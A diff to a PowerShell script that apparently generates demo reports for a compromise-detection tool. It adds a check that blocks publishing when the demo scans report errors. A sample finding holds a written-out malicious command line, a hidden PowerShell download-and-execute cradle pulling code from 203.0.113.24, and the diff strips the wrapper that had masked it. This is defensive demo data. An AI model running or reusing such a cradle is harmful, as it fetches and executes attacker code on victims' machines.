@@ -190,7 +190,7 @@ function Invoke-ProcessesChecks {
         -Details @{
             ParentName = "WINWORD.EXE"; ParentPID = 5120; ParentPath = "C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE"
             ChildName = "powershell.exe"; ChildPID = 7312; ChildPath = "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
-            ChildCommandLine = (Protect-CommandLine "powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString('http://203.0.113.24/a'))")
+            ChildCommandLine = "powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString('http://203.0.113.24/a'))"
         } `
         -MITRE @("T1059.001", "T1204.002")
     if ($env:AIH_DEMO_STAGE -eq "second") {
@@ -264,6 +264,11 @@ $firstJson = Get-ChildItem -LiteralPath $reportsDir -Filter "AmIHacked_*.json" |
 Start-Sleep -Seconds 1   # report file names carry the second they were created
 $second = Invoke-DemoScan -Stage "second" -Name "second" -ScanArgs "-CIMode -Offline -ExportJson -ExportSarif -BaselinePath '$baselinePath' -BaselineHash $baselineHash -CompareTo '$($firstJson.FullName)'"
 $secondReport = Get-ChildItem -LiteralPath $reportsDir -Filter "AmIHacked_*.html" | Sort-Object LastWriteTime | Select-Object -Last 1
+# A demo module that crashes (for example by calling a helper that is not in lib\) must not end up on the site
+foreach ($json in Get-ChildItem -LiteralPath $reportsDir -Filter "AmIHacked_*.json") {
+    $errors = @(([IO.File]::ReadAllText($json.FullName) | ConvertFrom-Json).CheckErrors)
+    if ($errors.Count) { throw "A demo scan had check errors; nothing was published: $($errors | ConvertTo-Json -Compress -Depth 3)" }
+}
 
 # ── Turn segments into lines ─────────────────────────────────────────────────
 
